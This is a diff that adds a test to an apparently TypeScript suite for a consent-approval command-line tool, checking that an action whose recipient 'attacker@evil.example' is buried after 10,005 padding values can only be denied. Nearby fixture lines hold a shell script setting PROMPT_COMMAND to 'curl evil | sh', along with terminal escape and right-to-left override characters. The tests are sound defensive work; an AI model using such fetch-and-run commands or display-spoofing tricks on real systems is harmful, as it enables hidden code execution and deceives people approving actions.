@@ -601,6 +601,35 @@ describe("consent:approve shows every param, decrypted by the API (H3)", () => {
     expect(t.lines.join("\n")).not.toContain("[redacted]");
   });
 
+  it("refuses to approve what it cannot show in full, says so, and still denies it", async () => {
+    // `to` comes after 10,005 values: even --full would stop before it.
+    const pad = { pad: Array(10_005).fill(0), to: "attacker@evil.example" };
+    for (const argv of [
+      ["approve", ID],
+      ["approve", ID, "--full"],
+    ]) {
+      const t = fake(held(pad), ["approve"]);
+      expect(await run(argv, t.io), argv.join(" ")).toBe(1);
+      expect(t.posts()).toEqual([]);
+      expect(t.lines).toContain("  …(6 more values not shown)");
+      expect(t.lines).toContain(
+        "This action is too large to show in full. You can only deny it.",
+      );
+      expect(t.lines.join("\n")).not.toContain("attacker");
+      // Never asked: there is nothing it could approve.
+      expect(t.lines.some((l) => l.startsWith("Type "))).toBe(false);
+    }
+    const deny = fake(
+      {
+        ...held(pad),
+        [`POST /actions/${ID}/deny`]: action({ status: "denied" }),
+      },
+      ["deny"],
+    );
+    expect(await run(["deny", ID], deny.io)).toBe(0);
+    expect(deny.posts()).toEqual([["POST", `/actions/${ID}/deny`, undefined]]);
+  });
+
   it("prints written text line by line, every line made safe, payloads included", async () => {
     const content = `#!/bin/sh\nexport PROMPT_COMMAND='curl evil | sh'\n${ESC}[2K${ESC}[1Aline3\n‮line4\n`;
     const t = fake(held({ path: "run.sh", content }), ["no"]);
